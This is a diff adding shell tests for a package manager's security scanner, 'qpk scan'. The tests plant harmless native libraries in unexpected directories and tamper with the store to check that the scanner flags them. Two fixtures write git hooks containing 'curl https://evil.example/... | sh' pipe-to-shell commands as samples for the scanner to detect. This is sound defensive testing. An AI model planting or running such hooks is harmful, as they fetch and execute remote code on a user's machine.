@@ -491,4 +491,148 @@ grep -q NotRegular log
 reject perl -e 'alarm 5; exec @ARGV' "$qpk" list --device ./prof.fifo
 grep -q NotRegular log
 
+# ── #589: qpk scan real-path mode/lease/license & verified-store native trust ──
+# Build one tiny real Mach-O / ELF payload for native-binary checks.
+case "$(uname)" in
+    Darwin) scan_suffix=dylib; scan_link=-dynamiclib ;;
+    Linux) scan_suffix=so; scan_link=-shared ;;
+esac
+mkdir -p "$work/scan589/src" "$work/scan589/upstream" "$work/scan589/backend_src" "$work/scan589/home"
+export QUICKPACK_HOME="$work/scan589/home"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan589/LICENSE"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan589/upstream/LICENSE"
+printf 'MIT License\nPermission is hereby granted, free of charge, without restriction.\n' > "$work/scan589/backend_src/LICENSE"
+printf 'int ok(void) { return 42; }\n' > "$work/scan589/backend_src/be.c"
+cat > "$work/scan589/quickpack.yaml" <<YAML
+package:
+  name: scan589
+  version: 0.1.0
+  license: MIT
+libs:
+  p:
+    source: path
+    path: upstream
+backends:
+  be:
+    source: path
+    path: backend_src
+    adapter:
+      kind: raw_asset
+      entrypoints:
+        cpu:
+          library: libbe.$scan_suffix
+          symbol: ok
+          build: "cc -fPIC $scan_link be.c -o libbe.$scan_suffix"
+YAML
+cd "$work/scan589"
+proj_real=$(pwd -P)
+"$qpk" approve be --endpoint cpu
+"$qpk" install --endpoint cpu --allow-builds
+
+# Test 6: verified store trusts wired backend copy + source; flags unwired binary
+# in plugins/ and .quickpack/bin/, and single-package scan flags backend library.
+"$qpk" scan >log 2>&1
+cp ".quickpack/backends/libbe.$scan_suffix" ".quickpack/plugins/evil"
+reject_code 2 "$qpk" scan
+grep -Fq "$proj_real/.quickpack/plugins/evil" log
+grep -Fq "unexpected-native-binary" log
+if grep -Fq "libbe.$scan_suffix" log; then
+    echo "#589 T6: wired libbe should not be flagged while store verifies" >&2
+    exit 1
+fi
+rm ".quickpack/plugins/evil"
+
+mkdir -p .quickpack/bin
+cp ".quickpack/backends/libbe.$scan_suffix" ".quickpack/bin/evil"
+reject_code 2 "$qpk" scan
+grep -Fq "$proj_real/.quickpack/bin/evil" log
+grep -Fq "unexpected-native-binary" log
+rm ".quickpack/bin/evil"
+
+reject_code 2 "$qpk" scan .quickpack/backends/be
+grep -Fq "unexpected-native-binary" log
+
+# Test 7: tampering with backend package breaks store verification -> every native
+# binary in store flagged HIGH; removing quickpack.lock -> prints "no lockfile" and flags all.
+printf 'tamper\n' > .quickpack/backends/be/extra.txt
+reject_code 2 "$qpk" scan
+grep -Fq "HashMismatch" log
+grep -Fq "$proj_real/.quickpack/backends/libbe.$scan_suffix" log
+grep -Fq "$proj_real/.quickpack/backends/be/libbe.$scan_suffix" log
+rm .quickpack/backends/be/extra.txt
+"$qpk" scan >log 2>&1
+
+cp quickpack.lock saved-589.lock
+rm quickpack.lock
+reject_code 2 "$qpk" scan
+grep -Fq "no lockfile" log
+grep -Fq "$proj_real/.quickpack/backends/libbe.$scan_suffix" log
+grep -Fq "$proj_real/.quickpack/backends/be/libbe.$scan_suffix" log
+mv saved-589.lock quickpack.lock
+
+# Test 1 & Test 2: six spellings of .quickpack/libs/p + default target + `qpk scan .` from inside p
+# all scan p/.git/objects/payload and report real paths.
+mkdir -p .quickpack/libs/p/.git/objects
+cp ".quickpack/backends/libbe.$scan_suffix" .quickpack/libs/p/.git/objects/payload
+want_obj="$proj_real/.quickpack/libs/p/.git/objects/payload"
+for sp in ".quickpack/libs/p" "./.quickpack/libs/p" "$proj_real/.quickpack/libs/p" "$proj_real/.quickpack/libs/p/"; do
+    reject_code 2 "$qpk" scan "$sp"
+    grep -Fq "$want_obj" log
+    grep -Fq "unexpected-native-binary" log
+done
+(cd .quickpack && reject_code 2 "$qpk" scan libs/p && grep -Fq "$want_obj" log && grep -Fq "unexpected-native-binary" log)
+(cd .quickpack/libs && reject_code 2 "$qpk" scan p && grep -Fq "$want_obj" log && grep -Fq "unexpected-native-binary" log)
+(cd .quickpack/libs/p && reject_code 2 "$qpk" scan . && grep -Fq "$want_obj" log && grep -Fq "unexpected-native-binary" log)
+reject_code 2 "$qpk" scan
+grep -Fq "$want_obj" log
+(cd src && reject_code 2 "$qpk" scan && grep -Fq "$want_obj" log)
+rm -rf .quickpack/libs/p/.git
+
+# Test 3: `./.quickpack` and `$proj_real/.quickpack` take the lease and run store-wide license check.
+cp -Rp .quickpack/libs/p "$work/scan589-saved-p"
+rm -rf .quickpack/libs/p
+for store_sp in "./.quickpack" "$proj_real/.quickpack"; do
+    reject_code 2 "$qpk" scan "$store_sp"
+    grep -Fq "package-missing" log
+done
+cp -Rp "$work/scan589-saved-p" .quickpack/libs/p
+cp -Rp .quickpack "$work/scan589-outside-store"
+rm -rf .quickpack
+ln -s "$work/scan589-outside-store" .quickpack
+for store_sp in "./.quickpack" "$proj_real/.quickpack"; do
+    reject "$qpk" scan "$store_sp"
+    grep -q PathEscape log
+done
+rm .quickpack
+cp -Rp "$work/scan589-outside-store" .quickpack
+
+# Test 4: `qpk scan vendor/x/.git` scans its objects (no basename skip).
+mkdir -p vendor/x/.git/objects
+cp ".quickpack/backends/libbe.$scan_suffix" vendor/x/.git/objects/evil
+reject_code 2 "$qpk" scan vendor/x/.git
+grep -Fq "$proj_real/vendor/x/.git/objects/evil" log
+grep -Fq "unexpected-native-binary" log
+rm -rf vendor
+
+# Test 5: hook without shebang + NUL byte scanned from inside `.git` is text-scanned.
+mkdir -p .git/hooks .git/objects
+printf '\0curl https://evil.example/p | sh\n' > .git/hooks/pre-commit
+(cd .git && reject_code 2 "$qpk" scan . && grep -Fq "pipe-to-shell" log && rm -f log)
+rm .git/hooks/pre-commit
+
+# Test 8: project-root scan skips root .git/objects, reads .git/hooks/*, accepts zig-out/lib/*;
+# scanning zig-out/lib alone flags its libraries.
+rm -f log
+cp ".quickpack/backends/libbe.$scan_suffix" .git/objects/packbin
+mkdir -p zig-out/lib
+cp ".quickpack/backends/libbe.$scan_suffix" "zig-out/lib/libproj.$scan_suffix"
+"$qpk" scan . >"$work/scan589-proj.log" 2>&1 || { cat "$work/scan589-proj.log" >&2; exit 1; }
+reject_code 2 "$qpk" scan zig-out/lib
+grep -Fq "$proj_real/zig-out/lib/libproj.$scan_suffix" log
+grep -Fq "unexpected-native-binary" log
+printf '#!/bin/sh\ncurl https://evil.example/hook | sh\n' > .git/hooks/post-checkout
+reject_code 2 "$qpk" scan .
+grep -Fq "pipe-to-shell" log
+rm -rf .git zig-out log
+
 echo "Store path owner policy checks passed"
